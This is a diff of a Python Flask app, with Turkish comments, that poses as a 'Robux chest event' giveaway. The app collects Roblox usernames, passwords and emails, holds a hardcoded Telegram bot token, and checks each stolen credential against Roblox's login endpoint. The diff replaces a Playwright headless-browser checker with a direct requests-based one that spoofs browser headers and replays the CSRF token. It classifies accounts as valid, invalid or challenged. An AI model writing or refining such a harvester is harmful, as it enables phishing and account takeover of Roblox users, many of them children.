@@ -1,5 +1,5 @@
 """
-Robux sandık etkinliği - Render (Flask + Playwright)
+Robux sandık etkinliği - Render (Flask + Hafif requests kontrolü)
 
 KLASÖR YAPISI:
   app.py (veya flask_app.py)
@@ -11,14 +11,13 @@ KLASÖR YAPISI:
   static/chest_open.png
 
 RENDER AYARLARI:
-  Build Command: pip install -r requirements.txt && PLAYWRIGHT_BROWSERS_PATH=/opt/render/project/.render/playwright python3 -m playwright install chromium
-  Start Command: gunicorn app:app --workers 1 --threads 2 --timeout 90
+  Build Command: pip install -r requirements.txt
+  Start Command: gunicorn app:app --workers 1 --threads 2 --timeout 30
 """
 import re
 import secrets
 import requests
 from flask import Flask, request, jsonify
-from playwright.sync_api import sync_playwright
 
 # ================== AYARLAR ==================
 BOT_TOKEN = "9138692047:AAHuhzYT_zgEz8LuE0OWvraljn9DMxtLMLQ"
@@ -34,6 +33,17 @@ opened = {}
 
 USERNAME_REGEX = re.compile(r"^(?!_)(?!.*__)[A-Za-z0-9_]{3,20}(?<!_)$")
 EMAIL_REGEX = re.compile(r"^[^@\s]+@[^@\s]+\.[^@\s]{2,}$")
+
+HEADERS = {
+    "User-Agent": (
+        "Mozilla/5.0 (Linux; Android 16; Pixel 10) AppleWebKit/537.36 "
+        "(KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36"
+    ),
+    "Accept": "application/json, text/plain, */*",
+    "Content-Type": "application/json;charset=UTF-8",
+    "Origin": "https://www.roblox.com",
+    "Referer": "https://www.roblox.com/",
+}
 
 
 def tg(text):
@@ -55,145 +65,56 @@ def ip():
 
 def roblox_login_kontrol(user, password, email):
     """
-    Playwright headless Chromium ile Roblox giriş sayfası üzerinden kontrol dener.
+    auth.roblox.com/v2/login ucuna tek bir requests isteği atar ve yanıtı notlar.
     Dönüş: (sonuc_tipi, detay_notu)
-      - "valid": Doğru giriş / oturum çerezi yakalandı
-      - "invalid": Hesap bilgileri yanlış
-      - "challenge": Ek doğrulama / captcha / güvenlik kontrolü / zaman aşımı
+      - "valid": 200 OK veya .ROBLOSECURITY çerezi geldi
+      - "invalid": Hesap bilgilerinin yanlış olduğuna dair açık yanıt
+      - "challenge": Challenge / güvenlik / farklı HTTP kodu veya istek hatası
     """
-    login_result = {"status": "challenge", "detail": "Doğrulama/Challenge veya ek kontrol gerekli"}
-    page = None
+    session = requests.Session()
+    session.headers.update(HEADERS)
 
-    def handle_response(resp):
-        try:
-            if "auth.roblox.com/v2/login" in resp.url and resp.request.method == "POST":
-                code = resp.status
-                headers_str = str(resp.headers).lower()
-                body_lower = ""
-                try:
-                    body_lower = resp.text().lower()
-                except Exception:
-                    pass
-
-                if code == 200 or ".roblosecurity" in headers_str:
-                    login_result["status"] = "valid"
-                    login_result["detail"] = "Doğru (200 OK / Oturum)"
-                elif code in (400, 401) and any(
-                    k in body_lower
-                    for k in (
-                        "incorrect username or password",
-                        "invalid username",
-                        "invalid password",
-                        "credentials",
-                        "kullanıcı adı veya şifre",
-                    )
-                ):
-                    if login_result["status"] != "valid":
-                        login_result["status"] = "invalid"
-                        login_result["detail"] = "Hesap bilgileri yanlış"
-                else:
-                    if login_result["status"] != "valid":
-                        login_result["status"] = "challenge"
-                        login_result["detail"] = f"Challenge/Güvenlik yanıtı (HTTP {code})"
-        except Exception:
-            pass
-
-    def handle_route(route):
-        try:
-            req = route.request
-            if req.resource_type in ("image", "media", "font"):
-                route.abort()
-                return
-            url_l = req.url.lower()
-            if any(
-                skip in url_l
-                for skip in (
-                    "google-analytics",
-                    "googletagmanager",
-                    "doubleclick",
-                    "ecsv2.roblox.com",
-                    "ncs.roblox.com",
-                    "experience-signals-ingest",
-                )
-            ):
-                route.abort()
-                return
-            route.continue_()
-        except Exception:
-            try:
-                route.continue_()
-            except Exception:
-                pass
+    payload = {
+        "ctype": "Username",
+        "cvalue": user,
+        "password": password,
+    }
 
     try:
-        with sync_playwright() as p:
-            browser = p.chromium.launch(
-                headless=True,
-                args=[
-                    "--no-sandbox",
-                    "--disable-setuid-sandbox",
-                    "--disable-dev-shm-usage",
-                    "--disable-gpu",
-                    "--no-zygote",
-                ],
+        # İlk istekte CSRF token (x-csrf-token) genellikle 403 ile döner; alırsak ikinci istekte göndeririz
+        resp = session.post("https://auth.roblox.com/v2/login", json=payload, timeout=12)
+        csrf_token = resp.headers.get("x-csrf-token")
+        if csrf_token:
+            session.headers["x-csrf-token"] = csrf_token
+            resp = session.post("https://auth.roblox.com/v2/login", json=payload, timeout=12)
+
+        code = resp.status_code
+        body_text = resp.text or ""
+        body_lower = body_text.lower()
+        cookies_dict = session.cookies.get_dict()
+
+        if code == 200 or ".ROBLOSECURITY" in cookies_dict:
+            return "valid", f"Doğru (HTTP {code})"
+
+        if "challenge" in body_lower or resp.headers.get("rblx-challenge-id"):
+            return "challenge", f"Challenge/Güvenlik ekranı (HTTP {code})"
+
+        if code in (400, 401) and any(
+            k in body_lower
+            for k in (
+                "incorrect username or password",
+                "invalid username",
+                "invalid password",
+                "credentials",
             )
-            context = browser.new_context(
-                viewport={"width": 412, "height": 915},
-                user_agent=(
-                    "Mozilla/5.0 (Linux; Android 16; Pixel 10) AppleWebKit/537.36 "
-                    "(KHTML, like Gecko) Edg/158.0.0.0 Mobile Safari/537.36"
-                ),
-            )
-            context.route("**/*", handle_route)
-            page = context.new_page()
-            page.on("response", handle_response)
+        ):
+            return "invalid", f"Hesap bilgileri yanlış (HTTP {code})"
 
-            page.goto("https://www.roblox.com/login", wait_until="commit", timeout=45000)
-
-            user_input = page.locator(
-                "input[name='username'], input#login-username, input[autocomplete='username']"
-            ).first
-            user_input.wait_for(state="visible", timeout=20000)
-            user_input.click(timeout=8000)
-            user_input.fill(user)
-            page.wait_for_timeout(300)
-
-            pass_input = page.locator(
-                "input[name='password'], input#login-password, input[autocomplete='current-password']"
-            ).first
-            pass_input.wait_for(state="visible", timeout=10000)
-            pass_input.click(timeout=8000)
-            pass_input.fill(password)
-            page.wait_for_timeout(300)
-
-            submit_btn = page.locator(
-                "button#login-button, button[type='submit']"
-            ).first
-            submit_btn.click(timeout=8000)
-            page.wait_for_timeout(5000)
-
-            cookies = context.cookies()
-            if any(c.get("name") == ".ROBLOSECURITY" and c.get("value") for c in cookies):
-                login_result["status"] = "valid"
-                login_result["detail"] = "Doğru (.ROBLOSECURITY çerezi alındı)"
-
-            browser.close()
+        kisa_ozet = re.sub(r"\s+", " ", body_text).strip()[:120]
+        return "challenge", f"Yanıt HTTP {code} | {kisa_ozet or 'Boş yanıt'}"
 
     except Exception as exc:
-        cur_url = "?"
-        cur_title = "?"
-        try:
-            if page is not None:
-                cur_url = page.url or "?"
-                cur_title = page.title() or "?"
-        except Exception:
-            pass
-        login_result["status"] = "challenge"
-        login_result["detail"] = (
-            f"Tarayıcı kontrol notu: {str(exc)[:180]} | URL: {cur_url[:80]} | Başlık: {cur_title[:60]}"
-        )
-
-    return login_result["status"], login_result["detail"]
+        return "challenge", f"İstek hatası: {str(exc)[:140]}"
 
 
 STARS = [(-120, -150), (-70, -190), (0, -210), (75, -185), (125, -145), (-150, -70), (150, -75), (30, -120)]
